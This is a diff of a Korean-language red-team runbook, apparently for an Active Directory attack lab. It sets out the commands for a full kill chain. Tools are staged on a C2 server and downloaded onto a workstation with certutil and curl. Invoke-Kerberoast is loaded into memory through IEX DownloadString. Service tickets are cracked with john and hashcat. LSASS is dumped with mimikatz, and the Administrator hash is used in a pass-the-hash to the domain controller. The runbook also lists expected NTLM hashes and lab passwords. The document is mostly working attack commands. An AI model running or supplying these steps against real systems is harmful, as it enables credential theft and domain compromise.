@@ -31,17 +31,23 @@ net stop wuauserv
 sc config wuauserv start=disabled
 ```
 
+C2 EC2에 도구 업로드 (Kali):
+
+```
+scp -i ~/.ssh/id_ed25519 ~/skylogis-killchain/tools/SharpHound.exe ubuntu@43.201.74.223:/tmp/
+scp -i ~/.ssh/id_ed25519 ~/skylogis-killchain/tools/mimikatz.exe ubuntu@43.201.74.223:/tmp/
+```
+
 C2 EC2에서 HTTP 서버 (Kali에서):
 
 ```
 ssh -i ~/.ssh/id_ed25519 ubuntu@43.201.74.223 "cd /tmp && python3 -m http.server 8080 &"
 ```
 
-SharpHound·mimikatz 다운로드 (SKY-PC01 cmd):
+SharpHound 다운로드 (SKY-PC01 cmd):
 
 ```
-certutil -urlcache -split -f http://10.30.10.20:8080/SharpHound.exe C:\Users\EMP-014\Downloads\SharpHound.exe
-certutil -urlcache -split -f http://10.30.10.20:8080/mimikatz.exe C:\Users\EMP-014\Downloads\mimikatz.exe
+curl http://10.30.10.20:8080/SharpHound.exe -o C:\Users\EMP-014\Downloads\SharpHound.exe
 ```
 
 ---
@@ -49,62 +55,47 @@ certutil -urlcache -split -f http://10.30.10.20:8080/mimikatz.exe C:\Users\EMP-0
 ## 2. SharpHound AD 수집 (SKY-PC01 cmd)
 
 ```
-mkdir C:\Users\Public\BloodHound
-"C:\Users\EMP-014\Downloads\SharpHound.exe" -c All --outputdirectory C:\Users\Public\BloodHound
+"C:\Users\EMP-014\Downloads\SharpHound.exe" -c All --outputdirectory C:\Users\EMP-014\Downloads
 ```
 
 ```
-dir C:\Users\Public\BloodHound\*.zip
+dir C:\Users\EMP-014\Downloads\*BloodHound*.zip
 ```
 
 ---
 
-## 3. Kerberoasting — PowerShell (SKY-PC01)
+## 3. Kerberoasting — Invoke-Kerberoast (SKY-PC01 PowerShell)
 
-> Rubeus 없이 PowerShell로 TGS 요청.
-
-PowerShell 열고:
-
-```powershell
-Add-Type -AssemblyName System.IdentityModel
-New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList "HTTP/sky-test01.skylogis.local"
-New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList "backup/SKY-DC01.skylogis.local"
-```
-
-TGS를 hashcat 형식으로 추출:
-
-```powershell
-$SPNs = @("HTTP/sky-test01.skylogis.local","backup/SKY-DC01.skylogis.local")
-foreach ($spn in $SPNs) {
-    $ticket = New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList $spn
-    $bytes = $ticket.GetRequest()
-    $hex = [BitConverter]::ToString($bytes) -replace '-'
-    Write-Output "SPN: $spn"
-    Write-Output $hex
-    Write-Output "---"
-}
-```
-
-또는 Invoke-Kerberoast 사용 (PowerView):
+> Invoke-Kerberoast.ps1을 C2 HTTP에서 메모리 로드.
 
 ```powershell
 IEX (New-Object Net.WebClient).DownloadString('http://10.30.10.20:8080/Invoke-Kerberoast.ps1')
-Invoke-Kerberoast -OutputFormat Hashcat | Select-Object -ExpandProperty Hash | Out-File C:\Users\Public\tgs.txt
-type C:\Users\Public\tgs.txt
+Invoke-Kerberoast -OutputFormat Hashcat | Select-Object -ExpandProperty Hash | Out-File -FilePath C:\Users\EMP-014\Downloads\tgs.txt
+type C:\Users\EMP-014\Downloads\tgs.txt
 ```
+
+기대 결과: EMP-011, svc_backup, svc_wms 3개 SPN의 TGS 해시.
 
 ---
 
 ## 4. hashcat 오프라인 크랙 (Kali)
 
-TGS 해시를 Kali로 복사 (복사-붙여넣기 또는 base64):
+tgs.txt 내용을 RDP에서 복사 → Kali에서 nano로 붙여넣기:
 
 ```
-hashcat -m 13100 /tmp/tgs.txt /usr/share/wordlists/rockyou.txt --force --potfile-disable -o /tmp/cracked.txt
+nano /tmp/tgs.txt
 ```
 
+GPU 없으면 john 사용:
+
 ```
-cat /tmp/cracked.txt
+john --format=krb5tgs --wordlist=/usr/share/wordlists/rockyou.txt /tmp/tgs.txt
+```
+
+GPU 있으면 hashcat:
+
+```
+hashcat -m 13100 /tmp/tgs.txt /usr/share/wordlists/rockyou.txt --force --potfile-disable -o /tmp/cracked.txt -D 1
 ```
 
 기대 결과:
@@ -118,7 +109,7 @@ cat /tmp/cracked.txt
 
 ## 5. 권한 상승 — EMP-011 runas (SKY-PC01)
 
-> EMP-011은 GG_ITOps 소속 → 로컬 Administrators 그룹.
+> EMP-011은 GG_ITOps 소속 → 로컬 Administrators 그룹 (D-35, GPO 제한 그룹).
 
 ```
 runas /user:SKYLOGIS\EMP-011 cmd.exe
@@ -130,61 +121,84 @@ runas /user:SKYLOGIS\EMP-011 cmd.exe
 
 ## 6. Mimikatz LSASS 덤프 (SKY-PC01 — EMP-011 관리자 cmd)
 
-```
-"C:\Users\EMP-014\Downloads\mimikatz.exe"
-```
-
-mimikatz 콘솔에서:
+EMP-011 cmd에서 UAC 상승 (관리자 cmd 획득):
 
 ```
-privilege::debug
-sekurlsa::logonpasswords
+powershell Start-Process cmd -Verb RunAs
 ```
 
-> svc_backup의 NTLM 해시, Administrator 해시 확인.
+> UAC 팝업에서 "예" 클릭 (EMP-011이 로컬 Administrators이므로 비밀번호 불필요).
+
+mimikatz 다운로드 (관리자 cmd에서):
+
+```
+curl http://10.30.10.20:8080/mimikatz.exe -o C:\Users\Public\mimikatz.exe
+```
+
+LSASS 덤프:
+
+```
+C:\Users\Public\mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"
+```
+
+기대 결과:
+
+| 계정 | NTLM 해시 |
+|------|-----------|
+| Administrator | cadfa155985dc9e1a840078bdafa2aa3 |
+| EMP-011 | 64f12cddaa88057e06a81b54e73b949b |
+| EMP-014 | e0376ac2bcba0742f37215a6aada608d |
+
+> Kerberos 프로바이더에서 Administrator 평문(`Sky@1234`)도 캐시 노출 — Credential Guard 미적용 증거.
 
 ---
 
-## 7. Pass-the-Hash → DC (SKY-PC01 — mimikatz)
+## 7. Pass-the-Hash → DC (SKY-PC01 — 관리자 cmd)
 
 ```
-sekurlsa::pth /user:svc_backup /domain:skylogis.local /ntlm:<해시>
+C:\Users\Public\mimikatz.exe "privilege::debug" "sekurlsa::pth /user:Administrator /domain:skylogis.local /ntlm:cadfa155985dc9e1a840078bdafa2aa3" "exit"
 ```
 
-PtH 세션 cmd에서:
+PtH로 열린 새 cmd에서 DC 접근 확인:
 
 ```
 dir \\SKY-DC01\C$
-whoami
 ```
 
-> `skylogis\svc_backup` + DC C$ 접근 성공 = DA 세션 획득.
+> DC C$ 디렉토리 목록 출력 = DA 세션 획득 성공.
+> `whoami`는 `skylogis\emp-011`로 나온다 — PtH는 네트워크 인증에만 Administrator 해시를 주입하므로 정상.
 
 ---
 
 ## 완료 확인
 
-- [ ] SharpHound 수집 완료
-- [ ] Kerberoasting: EMP-011, svc_backup TGS 획득
-- [ ] hashcat 크랙: 두 계정 비밀번호 확보
-- [ ] EMP-011 runas → 로컬 관리자 권한 획득
-- [ ] Mimikatz LSASS 덤프 → NTLM 해시 확보
-- [ ] PtH로 SKY-DC01 접근 성공 (DA 세션)
-- [ ] 시각 기록 (각 행위별 UTC 타임스탬프)
+- [x] SharpHound 수집 완료
+- [x] Kerberoasting: EMP-011, svc_backup, svc_wms TGS 획득
+- [x] john 크랙: EMP-011(`Password1`), svc_backup(`Qwerty123`) 확보
+- [x] EMP-011 runas → UAC 상승 → 로컬 관리자 권한 획득
+- [x] Mimikatz LSASS 덤프 → Administrator NTLM 해시 + 평문 확보
+- [x] PtH로 SKY-DC01 C$ 접근 성공 (DA 세션)
 
 ---
 
-## 참고: 네트워크 사전 설정
+## 참고: 사전 설정
 
-Stage 2의 네트워크 설정이 모두 완료되어 있어야 한다. 추가로:
+Stage 2의 네트워크 설정이 모두 완료되어 있어야 한다 (Stage 2 COMMANDS.md 하단 참조).
 
-### C2 EC2에 도구 업로드 (Kali)
+추가로 D-35 설정 필요:
+
+### SKY-PC01 로컬 Administrators에 GG_ITOps 추가
+
+> SKY-PC01 VM 콘솔에서 Administrator로 실행:
 
 ```
-scp -i ~/.ssh/id_ed25519 ~/skylogis-killchain/tools/SharpHound.exe ubuntu@43.201.74.223:/tmp/
-scp -i ~/.ssh/id_ed25519 ~/skylogis-killchain/tools/mimikatz.exe ubuntu@43.201.74.223:/tmp/
+net localgroup Administrators SKYLOGIS\GG_ITOps /add
 ```
 
-### RDP 접속용 사전 설정
+### C2 EC2에 Invoke-Kerberoast.ps1 업로드
 
-Stage 2 COMMANDS.md 하단의 pfSense·SKY-PC01 설정 참조.
+Kali에서:
+
+```
+ssh -i ~/.ssh/id_ed25519 ubuntu@43.201.74.223 "curl -s -o /tmp/Invoke-Kerberoast.ps1 https://raw.githubusercontent.com/EmpireProject/Empire/master/data/module_source/credentials/Invoke-Kerberoast.ps1"
+```
